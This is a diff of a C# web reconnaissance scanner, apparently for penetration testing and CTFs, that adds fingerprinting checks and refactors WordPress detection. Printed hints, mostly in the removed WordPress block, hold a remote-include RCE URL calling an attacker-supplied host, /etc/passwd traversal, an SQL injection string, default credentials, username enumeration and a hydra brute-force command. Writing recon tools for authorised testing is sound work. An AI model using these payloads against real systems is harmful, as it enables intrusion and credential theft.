@@ -39,7 +39,7 @@ namespace Reecon
             }
 
             Console.WriteLine($"Scanning {scanURL} - Please wait...");
-            
+
             // First - Scan the base page
             var httpInfo = Web.GetHttpInfo(scanURL);
             Uri uri = new Uri(scanURL);
@@ -350,7 +350,7 @@ namespace Reecon
 
             List<int> falsePositives = new List<int>();
             // Wildcard test
-            
+
             Guid wildcardGuid = Guid.NewGuid();
             string wildcardText = wildcardGuid.ToString();
             // Console.WriteLine("Generated Wildcard: " +  wildcardText);
@@ -372,7 +372,7 @@ namespace Reecon
                 falsePositives.Add(pageResult.PageText.Length);
                 falsePositives.Add(pageResult.PageText.Replace(wildcardText + "/", "").Length);
             }
-            
+
             // Base + Valid Extension (.png)
             pageResult = Web.GetHttpInfo(wildcardUrl + ".png");
             if (pageResult.PageText != null)
@@ -380,7 +380,7 @@ namespace Reecon
                 falsePositives.Add(pageResult.PageText.Length);
                 falsePositives.Add(pageResult.PageText.Replace(wildcardText + ".png", "").Length);
             }
-            
+
             // Base + Valid Extension (.php)
             pageResult = Web.GetHttpInfo(wildcardUrl + ".php");
             if (pageResult.PageText != null)
@@ -398,7 +398,7 @@ namespace Reecon
                 // Console.WriteLine("Excluding .wildcard replen: " +  pageResult.PageText.Replace("." + wildcardText, "").Length);
                 falsePositives.Add(pageResult.PageText.Replace("." + wildcardText, "").Length);
             }
-            
+
             // Folder wildcards can also be different
             pageResult = Web.GetHttpInfo(wildcardUrl + "/");
             if (pageResult.StatusCode == HttpStatusCode.OK && pageResult.PageText != null)
@@ -492,8 +492,22 @@ namespace Reecon
                 "functionRouter",
                 // APIs
                 "api",
+                "openapi.json",
+                // Spring Boot
+                "actuator",
+                // "swagger.json", yaml? xml?
+                "docs",
                 // GraphQL
                 "graphql",
+                // Prometheus
+                "metrics",
+                // Lazy devs
+                "testing",
+                // Wellness Checks
+                "health",
+                "healthz", // Kubernetes
+                // Generic Useful
+                "config",
                 // A bit CTFy
                 "server-status",
                 "LICENSE",
@@ -512,13 +526,14 @@ namespace Reecon
             {
                 string path = url + file;
                 HttpInfo response = Web.GetHttpInfo(path);
-                
+
                 // https://datatracker.ietf.org/doc/html/rfc7238
                 // The server's response payload usually contains a short hypertext note with a hyperlink to the new URI(s).
                 if (response.StatusCode == HttpStatusCode.PermanentRedirect && response.PageText == "/" + file.Trim('/'))
                 {
                     response.PageText = "";
                 }
+
                 if (response.StatusCode == HttpStatusCode.OK)
                 {
                     // Since it's readable - Let's deal with it!
@@ -532,10 +547,10 @@ namespace Reecon
                             && !falsePositives.Contains(pageText.Replace(file, "").Length)
                             // False Positive containing a lower-case instance of a search -_-
                             && !falsePositives.Contains(pageText.Replace(file.ToLower(), "").Length)
-                            )
+                        )
                         {
                             returnText += "- " + $"Common Path is readable: {url}{file} (Len: {pageText.Length} / RepLen: {pageText.Replace(file, "").Length})".Recolor(Recolor.Orange) + Environment.NewLine;
-                            
+
                             // Specific case for robots.txt since it's common and extra useful
                             if (file == "robots.txt")
                             {
@@ -782,7 +797,7 @@ namespace Reecon
                          response.PageText != null &&
                          !falsePositives.Contains(response.PageText.Length) &&
                          !falsePositives.Contains(response.PageText.Replace(file, "").Length)
-                         )
+                        )
                 {
                     returnText += $"-- Maybe, Maybe Not (Non-Native 404): {url}{file}" + Environment.NewLine;
                     // returnText += "-- Page Len: " + response.PageText.Length + Environment.NewLine;
@@ -833,17 +848,18 @@ namespace Reecon
             string authority = uri.Authority; // domain:port
 
             string domainToCheck = scheme + "://" + authority + "/";
-            
+
             // No particular order, although if something comes up very often, maybe I'll shift it more to the left
-            List<string> subdomains = ["www", "dev", "admin", "mail", "test", "staging", "panel", "portal", "nagios", "ftp", "status", "gitea", "storage", "code", "flow", "research"];
+            List<string> subdomains = ["www", "dev", "admin", "mail", "test", "staging", "panel", "portal", "nagios", "ftp", "status", "gitea", "storage", "code", "flow", "research", "qa", "db"];
             // AI
             subdomains.AddRange("model", "models");
-            
+
             // No need to search for / display www if we already know it's there
             if (excludeWww)
             {
                 subdomains.Remove("www");
             }
+
             var pageInfo = GetHttpInfo(url);
 
             // Something went really really wrong
@@ -1197,7 +1213,7 @@ namespace Reecon
             string customPort = theUri.IsDefaultPort ? "" : ":" + theUri.Port.ToString();
             string baseUrl = urlPrefix + "://" + httpInfo.Dns + customPort;
             string urlWithSlash = httpInfo.Url.EndsWith('/') ? httpInfo.Url : httpInfo.Url + '/';
-            
+
             // Checks
             Web_Technologies technologies = new Web_Technologies();
 
@@ -1406,7 +1422,7 @@ namespace Reecon
                         toReturn += "-- " + "MinIO AIStor Detected".Recolor(Recolor.Orange) + Environment.NewLine;
                         toReturn += "--- Try default creds: minioadmin / minioadmin" + Environment.NewLine;
                     }
-                    
+
                     // Apache
                     else if (serverText.StartsWith("Apache"))
                     {
@@ -1453,7 +1469,15 @@ namespace Reecon
                             toReturn += $"--- Enumeration: {urlWithSlash}dbNameHere/idHere" + Environment.NewLine;
                         }
                     }
-
+                    
+                    // DNVRS-Webs -- Dahua NVR / Hikvision 
+                    else if (serverText.StartsWith("DNVRS-Webs"))
+                    {
+                        toReturn += "-- Dahua NVR Detected" + Environment.NewLine;
+                        toReturn += "--- Possible Version Detection: /doc/script/lib/seajs/config/sea-config.js | grep -oP 'web_version=\"[^\"]+\"'" + Environment.NewLine;
+                        toReturn += "--- Possible Username Enum: /ISAPI/Security/sessionLogin/capabilities?username=admin&password=woofles" + Environment.NewLine;
+                    } 
+                    
                     // Fortinet
                     else if (serverText == "xxxxxxxx-xxxxx" && httpInfo.PageText != null && httpInfo.PageText.Contains("top.location=\"/remote/login\""))
                     {
@@ -1614,6 +1638,19 @@ namespace Reecon
                         toReturn += technologies.DrupalChecks(pageText, urlWithSlash);
                     }
                 }
+                
+                // Just WordPress for this one
+                if (responseHeaders.Any(x => x.Key.StartsWith("X-Redirect-By")))
+                {
+                    string redirectBy = responseHeaders.GetValues("X-Redirect-By").First();
+                    responseHeaders.Remove("X-Redirect-By");
+                    toReturn += "- X-Redirect-By: " + redirectBy + Environment.NewLine;
+                    if (redirectBy == "WordPress")
+                    {
+                        toReturn += technologies.WordPressChecks(pageText, urlWithSlash, dns);
+                    }
+                    
+                }
 
                 if (responseHeaders.Any(x => x.Key == "X-Powered-By"))
                 {
@@ -1630,18 +1667,24 @@ namespace Reecon
                         }
                     }
 
+                    // Echo
+                    if (poweredBy.Contains("Echo"))
+                    {
+                        toReturn += "-- " + "Echo Detected (Golang Based)".Recolor(Recolor.Orange) + Environment.NewLine;
+                    }
+                    
                     // JBoss
                     if (poweredBy.Contains("JBoss"))
                     {
                         toReturn += "-- " + "JBoss Detected - Run jexboss - https://github.com/joaomatosf/jexboss <-----".Recolor(Recolor.Orange) + Environment.NewLine;
                     }
-                    
+
                     // Next.js
                     else if (poweredBy == "Next.js")
                     {
-                        toReturn += technologies.NextJsChecks(httpInfo.PageText, urlWithSlash);
+                        toReturn += technologies.NextJsChecks(pageText, urlWithSlash);
                     }
-                    
+
                     // Strapi
                     else if (poweredBy == "Strapi <strapi.io>")
                     {
@@ -1709,7 +1752,7 @@ namespace Reecon
                         toReturn += "-- " + "Search in: https://raw.githubusercontent.com/righel/gitlab-version-nse/main/gitlab_hashes.json".Recolor(Recolor.Orange) + Environment.NewLine;
                         toReturn += "--- " + "CVE-2021-22205: 11.9.0 to 13.8.7, 13.9.0 to 13.9.5, 13.10.0 to 13.10.2 (Inclusive)".Recolor(Recolor.Orange) + Environment.NewLine;
                         toReturn += "--- " + "CVE-2023-7028: 16.1 to 16.1.5, 16.2 to 16.2.8, 16.3 to 16.3.6, 16.4 to 16.4.4, 16.5 to 16.5.5, 16.6 to 16.6.3, 16.7 to 16.7.1 (Inclusive)".Recolor(Recolor.Orange) + Environment.NewLine;
-                        
+
                         // https://docs.gitlab.com/releases/patches/patch-release-gitlab-19-3-2-released/#cve-2026-85706---path-traversal-issue-in-repository-commits-api-impacts-gitlab-ceee
                         // Defenders should also hunt through log files for HTTP POST requests to "/api/v4/projects/{id}/repository/commits/" URIs containing "file.path" parameters to identify potential exploitation attempts.
                         toReturn += "--- " + "CVE-2026-85706: GitLab CE/EE: all versions from 18.7 before 19.1.8, 19.2 before 19.2.6, and 19.3 before 19.3.2".Recolor(Recolor.Orange) + Environment.NewLine;
@@ -1730,7 +1773,7 @@ namespace Reecon
                         toReturn += "-- " + "Possible Vulnerable Version Detected - https://www.komodosec.com/post/when-all-else-fails-find-a-0-day <-----".Recolor(Recolor.Orange) + Environment.NewLine;
                     }
                 }
-                
+
                 // Kabana
                 if (responseHeaders.Any(x => x.Key == "kbn-name"))
                 {
@@ -1746,7 +1789,7 @@ namespace Reecon
                     responseHeaders.Remove("kbn-version");
                     toReturn += $"- kbn-version: {kbnVersion}" + Environment.NewLine;
                 }
-                
+
                 // Kubernetes
                 if (responseHeaders.Any(x => x.Key.StartsWith("X-Kubernetes-")))
                 {
@@ -1830,7 +1873,7 @@ namespace Reecon
                         {
                             toReturn += "-- " + "Vulnerable version 1.2.22 detected - CVE-2022-46169" + Environment.NewLine;
                         }
-                        
+
                         // May be duped - Will fix later if there's a second 1.2.22
                         if (pageText != null && pageText.Contains("versionInfo'>Version "))
                         {
@@ -1892,7 +1935,7 @@ namespace Reecon
                 {
                     string csp = responseHeaders.GetValues("Content-Security-Policy").First();
                     toReturn += "- Content-Security-Policy: " + csp + Environment.NewLine;
-                    toReturn += "-- Verify security with: https://csp-evaluator.withgoogle.com/" + Environment.NewLine;
+                    toReturn += "-- Verify CSP with: https://csp-evaluator.withgoogle.com/" + Environment.NewLine;
                 }
 
                 // Might be useful
@@ -1904,6 +1947,14 @@ namespace Reecon
                     {
                         toReturn += "- Content Type: " + contentType + Environment.NewLine;
                     }
+                }
+                
+                // Versions
+                if (contentHeaders.LastModified != null)
+                {
+                    string lastModified = contentHeaders.LastModified?.Date.ToString(CultureInfo.InvariantCulture) ?? "";
+                    contentHeaders.Remove("Last-Modified");
+                    toReturn += "- Last Modified: " + lastModified + Environment.NewLine;
                 }
 
                 if (responseHeaders.Date != null && responseHeaders.Date.HasValue)
@@ -1942,42 +1993,28 @@ namespace Reecon
                 // Meta tags
                 if (pageText.Contains("<meta name="))
                 {
-                    List<string> pageLines = pageText.Split(new[] { "\r\n", "\r", "\n" }, StringSplitOptions.RemoveEmptyEntries).ToList();
-                    List<string> metaTags = pageLines.Where(x => x.Contains("<meta name=")).ToList();
+                    var metaTagRegex = new Regex(@"<meta\b[^>]*>", RegexOptions.IgnoreCase);
                     
-                    // And now process them!
-                    foreach (string metaTag in metaTags)
+                    // Matches attribute name and its value (quoted or unquoted)
+                    // Parsing HTML with regex - What could possibly go wrong?
+                    // https://stackoverflow.com/questions/1732348/regex-match-open-tags-except-xhtml-self-contained-tags
+                    
+                    var attrRegex = new Regex(@"(?<name>\w+)\s*=\s*(?:""(?<val>[^""]*)""|'(?<val>[^']*)'|(?<val>[^\s>]+))", RegexOptions.IgnoreCase);
+
+                    foreach (Match tagMatch in metaTagRegex.Matches(pageText))
                     {
-                        // String the start / end chars
-                        string cleanedMetaTag = metaTag.Trim(new [] {' ', '\t'});
-                        
-                        // Remove any "'s to account for variations (name=x content=y VS name="x" content="y"
-                        cleanedMetaTag = cleanedMetaTag.Replace("\"", "");
-                        
-                        // Remove the end
-                        if (cleanedMetaTag.EndsWith("/>"))
+                        string tag = tagMatch.Value;
+
+                        string? tagName = attrRegex.Matches(tag).FirstOrDefault(m => m.Groups["name"].Value.Equals("name", StringComparison.OrdinalIgnoreCase))?.Groups["val"].Value;
+
+                        string? tagValue = attrRegex.Matches(tag).FirstOrDefault(m => m.Groups["name"].Value.Equals("content", StringComparison.OrdinalIgnoreCase))?.Groups["val"].Value;
+
+                        if (tagName == null)
                         {
-                            cleanedMetaTag = cleanedMetaTag.Substring(0, cleanedMetaTag.LastIndexOf("/>", StringComparison.Ordinal));
-                            cleanedMetaTag = cleanedMetaTag.Trim(); // " />
+                            continue;
                         }
-                        else if (cleanedMetaTag.EndsWith('>'))
-                        {
-                            cleanedMetaTag = cleanedMetaTag.Substring(0, cleanedMetaTag.LastIndexOf('>'));
-                        }
-                        
-                        // Remove the start 
-                        cleanedMetaTag = cleanedMetaTag.Remove(0, cleanedMetaTag.IndexOf("name=" , StringComparison.Ordinal) + 5);
-
-                        
-
-                        string tagName = cleanedMetaTag.Split(' ')[0];
-                        string tagValue = cleanedMetaTag.Remove(0, cleanedMetaTag.IndexOf("content=", StringComparison.Ordinal) + 8);
-
-                        // For debugging
-                        // Console.WriteLine("x -> " + tagName + "<->" + tagValue);
-
                         // Generator
-                        if (tagName == "generator")
+                        if (tagName == "generator" && tagValue != null)
                         {
                             if (tagValue.StartsWith("concrete5 - "))
                             {
@@ -2000,6 +2037,7 @@ namespace Reecon
                             }
                             else if (tagValue.StartsWith("WordPress "))
                             {
+                                toReturn += technologies.WordPressChecks(pageText, urlWithSlash, dns);
                                 // Do nothing - WordPress is more thoroughly checked further down
                             }
                             else if (tagValue.StartsWith("Ghost "))
@@ -2054,10 +2092,10 @@ namespace Reecon
                             if (tagValue == "go, git, self-hosted, gogs")
                             {
                                 toReturn += "- " + "Gogs detected!".Recolor(Recolor.Orange) + Environment.NewLine;
-                                
+
                                 // Version
                                 string versionHash = pageText.Remove(0, pageText.IndexOf("/js/gogs.js?v=") + 14);
-                                versionHash = versionHash.Substring(0,  pageText.IndexOf('"') - 1);
+                                versionHash = versionHash.Substring(0, pageText.IndexOf('"') - 1);
                                 toReturn += $"-- Version Hash: {versionHash}" + Environment.NewLine;
                                 // 5084b4a9b77a506f5e287e82e945e1c6882b827a
                                 var githubData = Web.GetHttpInfo($"https://raw.githubusercontent.com/gogs/gogs/{versionHash}/gogs.go");
@@ -2322,308 +2360,18 @@ namespace Reecon
 
                 // Next.js - Check 2 - This is messy, but should only trigger if Powered-By does not trigger
                 if ((pageText?.Contains("/_next/static/css/", StringComparison.OrdinalIgnoreCase) ?? false)
-                    && !responseHeaders.Any(h => h.Key.Equals("X-Powered-By", StringComparison.OrdinalIgnoreCase) 
+                    && !responseHeaders.Any(h => h.Key.Equals("X-Powered-By", StringComparison.OrdinalIgnoreCase)
                                                  && h.Value.Any(v => v.Equals("Next.js", StringComparison.OrdinalIgnoreCase))))
                 {
-                    toReturn += technologies.NextJsChecks(httpInfo.PageText, urlWithSlash);
+                    toReturn += technologies.NextJsChecks(pageText, urlWithSlash);
                 }
-                    
+
                 // Wordpress
-                // TODO: /?rest_route=/ - REF: https://github.com/Chocapikk/wpprobe
                 //if (PageText.Contains("/wp-content/themes/") && (PageText.Contains("/wp-includes/") || PageText.Contains("/wp-includes\\")))
                 // Some Wordpress pages don't contain "wp-content" (Ref: HTB Acute)
-                if (pageText != null && (pageText.Contains("/wp-includes/") || pageText.Contains("/wp-includes\\")))
+                if (pageText != null && (pageText.Contains("/wp-includes/") || pageText.Contains("/wp-includes\\") || pageText.Contains("/wp-json/")))
                 {
-                    toReturn += "- " + "WordPress detected!".Recolor(Recolor.Orange) + Environment.NewLine;
-
-                    // Basic version check
-                    if (pageText.Contains("<meta name=\"generator\" content=\"WordPress "))
-                    {
-                        string wpVersion = pageText.Remove(0, pageText.IndexOf("<meta name=\"generator\" content=\"WordPress ", StringComparison.Ordinal));
-                        wpVersion = wpVersion.Remove(0, wpVersion.IndexOf("WordPress ", StringComparison.Ordinal) + "WordPress ".Length);
-                        wpVersion = wpVersion.Substring(0, wpVersion.IndexOf('"')).Trim();
-                        toReturn += "-- " + $"WordPress Version: {wpVersion}".Recolor(Recolor.Orange) + Environment.NewLine;
-                    }
-
-                    // Basic User Enumeration - Need to combine these two...
-                    // There's also /wordpress/?author=2 and so on which lists users not found in these
-                    List<string> wpUsers = [];
-                    var wpUserTestOne = Web.GetHttpInfo($"{baseUrl}/wp-json/wp/v2/users");
-                    if (wpUserTestOne.StatusCode == HttpStatusCode.OK && wpUserTestOne.PageText != null)
-                    {
-                        var document = JsonDocument.Parse(wpUserTestOne.PageText);
-                        foreach (JsonElement element in document.RootElement.EnumerateArray())
-                        {
-                            string? wpUserName = element.GetProperty("name").GetString();
-                            string? wpUserSlug = element.GetProperty("slug").GetString();
-                            if (wpUserName != null && wpUserSlug != null && !wpUsers.Contains(wpUserName))
-                            {
-                                wpUsers.Add(wpUserSlug);
-                                toReturn += "-- " + $"Wordpress User Found: {wpUserName} (Username: {wpUserSlug})".Recolor(Recolor.Orange) + Environment.NewLine;
-                            }
-                        }
-                    }
-
-                    var wpUserTestTwo = Web.GetHttpInfo($"{baseUrl}/index.php/wp-json/wp/v2/users");
-                    if (wpUserTestTwo.StatusCode == HttpStatusCode.OK && wpUserTestTwo.PageText != null)
-                    {
-                        JsonDocument document = JsonDocument.Parse(wpUserTestTwo.PageText);
-                        foreach (JsonElement element in document.RootElement.EnumerateArray())
-                        {
-                            string? wpUserName = element.GetProperty("name").GetString();
-                            string? wpUserSlug = element.GetProperty("slug").GetString();
-                            if (wpUserName != null && wpUserSlug != null && !wpUsers.Contains(wpUserName))
-                            {
-                                wpUsers.Add(wpUserSlug);
-                                toReturn += "-- " + $"Wordpress User Found: {wpUserName} (Username: {wpUserSlug})".Recolor(Recolor.Orange) + Environment.NewLine;
-                            }
-                        }
-                    }
-
-                    // List Plugins
-                    if (pageText.Contains("/wp-content/plugins/"))
-                    {
-                        List<string> pluginSearcher = pageText.Split(["/wp-content/plugins/"], StringSplitOptions.None).ToList();
-                                                
-                        // Fix some weird edge-cases
-                        pluginSearcher.RemoveAll(x => x.StartsWith('\'') || x.StartsWith('*'));
-
-                        // If it contains a plugin, then splitting by the plugin string has the first item being the text before it
-
-                        // To Test:
-                        // 2+ Plugins
-                        // See if there is a commonality in the format
-                        if (pluginSearcher.Count >= 2)
-                        {
-                            pluginSearcher.RemoveAt(0);
-                        }
-
-                        string homePath = Environment.GetEnvironmentVariable("HOME") ?? ""; // On Linux - HOMEPATH on Windows - May add later.
-                        // v3 requires an API key
-                        // We can use this in the meantime
-                        // https://github.com/Boreas37/onyx-db/raw/refs/heads/main/wordfence-latest.json.gz
-                        string wordfenceFileLocation = homePath + "/.local/share/reecon/wordfence.json";
-                        bool hasWordfence = false;
-                        string wordfenceData = "";
-                        if (File.Exists(wordfenceFileLocation))
-                        {
-                            toReturn += "-- Wordfence file Found - Database Loaded" + Environment.NewLine;
-                            hasWordfence = true;
-                            wordfenceData = File.ReadAllText(wordfenceFileLocation);
-                        }
-
-                        List<string> pluginList = new List<string>();
-                        // Unique bug case with certain formats - Include this to fix it (wpscan also bugs on it)
-                        pluginList.Add("*\",\"");
-
-                        foreach (string plugin in pluginSearcher)
-                        {
-                            // Plugin Found: adrotate/library/jquery.adrotate.clicktracker.js
-                            // /wp-content/plugins/adrotate/readme.txt
-                            string pluginName = plugin.Substring(0, plugin.IndexOf(' ') - 1);
-                            pluginName = pluginName.Substring(0, pluginName.IndexOf('/'));
-                            Version? pluginVersion = null;
-                            if (!pluginList.Contains(pluginName))
-                            {
-                                pluginList.Add(pluginName);
-                                toReturn += "-- " + $"Plugin Found: {pluginName}".Recolor(Recolor.Orange) + Environment.NewLine;
-                                if (pluginName == "social-warfare")
-                                {
-                                    toReturn += "--- " + "Possible Vulnerable Plugin Detected (Vuln if <= 3.5.2) - CVE-2019-9978".Recolor(Recolor.Orange) +
-                                                $" - {urlWithSlash}wp-admin/admin-post.php?swp_debug=load_options&swp_url=http://yourIPHere:5901/rce.txt" + Environment.NewLine;
-                                    toReturn += "---- rce.txt: <pre>system('cat /etc/passwd')</pre>" + Environment.NewLine;
-                                    toReturn += $"---- Verify Version: {urlWithSlash}wp-content/plugins/social-warfare/readme.txt - Scroll down to Changelog" + Environment.NewLine;
-                                }
-                                // html5-video-player-pro VS html5-video-player-pro-pro
-                                else if (pluginName.StartsWith("html5-video-player-pro"))
-                                {
-                                    toReturn += "--- " + "Possible Vulnerable Plugin (HTML5 Video Player Pro) Detected (Vuln if < 2.5.25) - CVE-2024-1061".Recolor(Recolor.Orange) + Environment.NewLine;
-                                }
-                                else if (pluginName == "wp-with-spritz")
-                                {
-                                    // Not even a CVE - Lame
-                                    toReturn += "--- " + "Vulnerable Plugin Detected".Recolor(Recolor.Orange) + $" - {urlWithSlash}wp-content/plugins/wp-with-spritz/wp.spritz.content.filter.php?url=/etc/passwd" + Environment.NewLine;
-                                }
-                                else if (pluginName == "really-simple-ssl")
-                                {
-                                    toReturn += "--- " + "Possible Vulnerable Plugin (Really Simple Security) Detected (Vuln if 9.0.0 -> 9.1.1.1) - CVE-2024-10924".Recolor(Recolor.Orange) + Environment.NewLine;
-                                }
-                                // buddyforms < 2.7.8
-                                // https://wpscan.com/vulnerability/a554091e-39d1-4e7e-bbcf-19b2a7b8e89f/
-
-                                // jsmol2wp < 1.08
-                                // CVE-2018-20463
-                                else
-                                {
-                                    // I haven't set anything specific - Look for some versions
-                                    string readmeLoc = $"{urlWithSlash}wp-content/plugins/{pluginName}/readme.txt";
-                                    var pluginReadme = Web.GetHttpInfo(readmeLoc);
-                                    if (pluginReadme.StatusCode == HttpStatusCode.OK && pluginReadme.PageText?.Length > 0)
-                                    {
-                                        toReturn += $"--- Plugin readme found: {readmeLoc}" + Environment.NewLine;
-                                        if (pluginReadme.PageText.Contains("Stable tag: "))
-                                        {
-                                            string pluginVersionText = pluginReadme.PageText.Remove(0, pluginReadme.PageText.IndexOf("Stable tag: ", StringComparison.Ordinal) + "Stable tag: ".Length);
-                                            pluginVersionText = pluginVersionText.Substring(0, pluginVersionText.IndexOf('\n')).Trim('\r');
-                                            pluginVersion = Version.Parse(pluginVersionText); // Used below
-                                            toReturn += "--- " + $"Plugin version: {pluginVersionText}".Recolor(Recolor.Orange) + Environment.NewLine;
-                                        }
-                                    }
-                                    // Some use changelog.txt instead
-                                    else
-                                    {
-                                        string changelogLoc = $"{urlWithSlash}wp-content/plugins/{pluginName}/changelog.txt";
-                                        var changelogReadme = Web.GetHttpInfo(changelogLoc);
-                                        if (changelogReadme.StatusCode == HttpStatusCode.OK)
-                                        {
-                                            toReturn += $"--- Plugin changelog found: {changelogLoc}" + Environment.NewLine;
-                                            // Each is different, so can't really get anything useful
-                                        }
-                                    }
-                                }
-
-                                // TODO: Version Filtering if the version was detected above
-                                if (hasWordfence)
-                                {
-                                    bool foundEntry = false;
-                                    using (JsonDocument document = JsonDocument.Parse(wordfenceData))
-                                    {
-                                        var root = document.RootElement;
-                                        var entries = root.EnumerateObject();
-                                        // Limit by Software
-                                        bool wordfenceHeaderShown = false;
-                                        foreach (JsonProperty entryItem in entries)
-                                        {
-                                            entryItem.Value.TryGetProperty("software", out JsonElement entrySoftware);
-                                            var softwareEntries = entrySoftware.EnumerateArray();
-                                            foreach (JsonElement softwareItem in softwareEntries)
-                                            {
-                                                if (softwareItem.TryGetProperty("slug", out JsonElement softwareSlug) && softwareSlug.GetString() == pluginName)
-                                                {
-                                                    foundEntry = true;
-                                                    string? title = entryItem.Value.GetProperty("title").GetString();
-                                                    string? description = entryItem.Value.GetProperty("description").GetString();
-                                                    string? cve = entryItem.Value.GetProperty("cve").GetString();
-                                                    bool isVuln = true;
-                                                    if (entryItem.Value.TryGetProperty("software", out _))
-                                                    {
-                                                        JsonProperty affectedVersions = entryItem.Value.GetProperty("software").EnumerateArray().First().GetProperty("affected_versions").EnumerateObject().First();
-                                                        Version.TryParse(affectedVersions.Value.GetProperty("from_version").GetString(), out Version? fromVersion);
-                                                        Version.TryParse(affectedVersions.Value.GetProperty("to_version").GetString(), out Version? toVersion);
-                                                        // If it's invalid - Include it. If the data is wrong - They can decide, or maybe I can debug later.
-                                                        fromVersion = fromVersion == null ? Version.Parse("0.0.0") : fromVersion;
-                                                        toVersion = toVersion == null ? Version.Parse("999.999.999") : toVersion;
-                                                        /*
-                                                        Debugging
-                                                        toReturn += $"---- FromVersion: {fromVersion}";
-                                                        toReturn += $"---- ToVersion: {toVersion}";
-                                                        */
-                                                        if (pluginVersion != null)
-                                                        {
-                                                            if (pluginVersion > toVersion || pluginVersion < fromVersion)
-                                                            {
-                                                                isVuln = false;
-                                                            }
-                                                        }
-                                                        else
-                                                        {
-                                                            isVuln = true; // No idea - Just return it
-                                                        }
-                                                    }
-                                                    else
-                                                    {
-                                                        toReturn += $"---- software cannot TryGetProperty";
-                                                    }
-
-                                                    if (isVuln)
-                                                    {
-                                                        if (!wordfenceHeaderShown)
-                                                        {
-                                                            toReturn += "--- " + "Wordfence Entry Found".Recolor(Recolor.Orange) + Environment.NewLine;
-                                                            wordfenceHeaderShown = true;
-                                                        }
-
-                                                        toReturn += "---- " + $"Title: {cve} - {title}" + Environment.NewLine;
-                                                        toReturn += "---- " + $"Description: {description}" + Environment.NewLine;
-                                                    }
-                                                }
-                                            }
-                                        }
-                                    }
-
-                                    if (!foundEntry)
-                                    {
-                                        toReturn += $"--- No Wordfence Entry Found for {pluginName} - Probably not vulnerable." + Environment.NewLine;
-                                    }
-                                }
-                                
-                                // Themes?
-                            }
-                        }
-                    }
-
-                    // Check for public folders
-                    var contentDir = Web.GetHttpInfo($"{urlWithSlash}wp-content/");
-                    if (contentDir.StatusCode == HttpStatusCode.OK && contentDir.PageText?.Length != 0)
-                    {
-                        toReturn += "-- " + $"{urlWithSlash}wp-content/ is public".Recolor(Recolor.Orange) + Environment.NewLine;
-                    }
-
-                    var pluginsDir = Web.GetHttpInfo($"{urlWithSlash}wp-content/plugins/");
-                    if (pluginsDir.StatusCode == HttpStatusCode.OK && pluginsDir.PageText?.Length != 0)
-                    {
-                        toReturn += "-- " + $"{urlWithSlash}wp-content/plugins/ is public".Recolor(Recolor.Orange) + Environment.NewLine;
-                    }
-
-                    // And then return the general wpscan enum info
-                    toReturn += $"-- User Enumeration: wpscan --url {urlWithSlash} --enumerate u1-5" + Environment.NewLine;
-                    toReturn += $"-- Plugin Enumeration: wpscan --url {urlWithSlash} --enumerate p" + Environment.NewLine;
-                    toReturn += $"-- User + Plugin Enumeration: wpscan --url {urlWithSlash} --enumerate u1-5,p" + Environment.NewLine;
-                    toReturn += $"-- Aggressive Plugin Enumeration (Slow): wpscan --url {urlWithSlash} --plugins-detection aggressive" + Environment.NewLine;
-
-                    // Checking for wp-login.php
-                    var wplogin = GetHttpInfo($"{baseUrl}/wp-login.php");
-                    string wpLoginPath = "/blog/wp-login.php";
-                    if (wplogin.StatusCode == HttpStatusCode.OK && wplogin.PageText != null && wplogin.PageText.Contains("action=lostpassword"))
-                    {
-                        wpLoginPath = "/wp-login.php";
-                    }
-
-                    // More aggressive plugin detection
-                    // TODO: Add more
-
-                    // wpDiscuz
-                    // Can also be found by view-source of a specific page
-                    // Maybe find the first post, and enumerate all wp* ?
-                    var wpdiscuz = GetHttpInfo($"{urlWithSlash}wp-content/plugins/wpdiscuz/readme.txt");
-                    if (wpdiscuz.StatusCode == HttpStatusCode.OK && wpdiscuz.PageText != null && wpdiscuz.PageText.Contains("wpDiscuz "))
-                    {
-                        toReturn += "-- wpDiscuz detected - Bug Reelix to update this.".Recolor(Recolor.Orange) + Environment.NewLine;
-                        string version = wpdiscuz.PageText.Remove(0, wpdiscuz.PageText.IndexOf("Stable tag: ", StringComparison.Ordinal) + 12);
-                        version = version.Split(Environment.NewLine)[0];
-                        toReturn += $"--- Location: {urlWithSlash}wp-content/plugins/wpdiscuz/readme.txt" + Environment.NewLine;
-                        toReturn += $"--- Version: {version}" + Environment.NewLine;
-                        toReturn += "--- If 7.0.4 -> https://www.exploit-db.com/raw/49967" + Environment.NewLine;
-                    }
-
-                    // simple-backup (Vuln plugin)
-                    var wpSimpleBackup = GetHttpInfo($"{urlWithSlash}wp-content/plugins/simple-backup/readme.txt");
-                    if (wpSimpleBackup.StatusCode == HttpStatusCode.OK && wpSimpleBackup.PageText != null && wpSimpleBackup.PageText.Contains("Name: Simple Backup"))
-                    {
-                        toReturn += "-- " + "Wordpress Plugin Simple Backup Detected - Bug Reelix to update this.".Recolor(Recolor.Orange) + Environment.NewLine;
-                        toReturn += "--- https://packetstormsecurity.com/files/131919/WordPress-Simple-Backup-Plugin-Arbitrary-Download.html" + Environment.NewLine;
-                    }
-
-                    // wp-advanced-search - /wp-content/plugins/wp-advanced-search/
-                    // https://wpscan.com/vulnerability/2ddd6839-6bcb-4bb8-97e0-1516b8c2b99b/ - CVE-2024-9796
-                    // https://www.acunetix.com/vulnerabilities/web/wordpress-plugin-wordpress-wp-advanced-search-sql-injection-3-3-6/ - CVE-2020-12104
-                    // < 3.3.9.2 
-                    // https://wordpress.ddev.site/wp-content/plugins/wp-advanced-search/class.inc/autocompletion/autocompletion-PHP5.5.php?q=admin&t=wp_users%20UNION%20SELECT%20user_pass%20FROM%20wp_users--&f=user_login&type=&e
-
-                    // Other: https://www.wordfence.com/threat-intel/vulnerabilities/wordpress-plugins/{url-plugin-name}
-
-                    // Plugins done - Add a basic user brute force command
-                    toReturn += $"-- hydra -L users.txt -P passwords.txt {dns} http-post-form \"{wpLoginPath}:log=^USER^&pwd=^PASS^&wp-submit=Log In&testcookie=1:The password you entered for the username\" -I -t 50" + Environment.NewLine;
+                    toReturn += technologies.WordPressChecks(pageText, urlWithSlash, dns);
                 }
             }
 
@@ -2717,12 +2465,13 @@ namespace Reecon
             try
             {
                 var result = DownloadString($"https://{target}:{port}/", Method: HttpMethod.Head);
-                
+
                 // Technically it could also fail if HEAD's are blocked - Will need to run into that when I find it
                 if (result.StatusCode == HttpStatusCode.RequestTimeout || result.StatusCode == HttpStatusCode.ExpectationFailed) // ExpectationFailed = Nope
                 {
                     return false;
                 }
+
                 return true;
             }
             catch (Exception ex)
@@ -2788,11 +2537,11 @@ namespace Reecon
             {
                 request.Headers.Add("User-Agent", "Reecon (https://github.com/Reelix/reecon)");
             }
-            
+
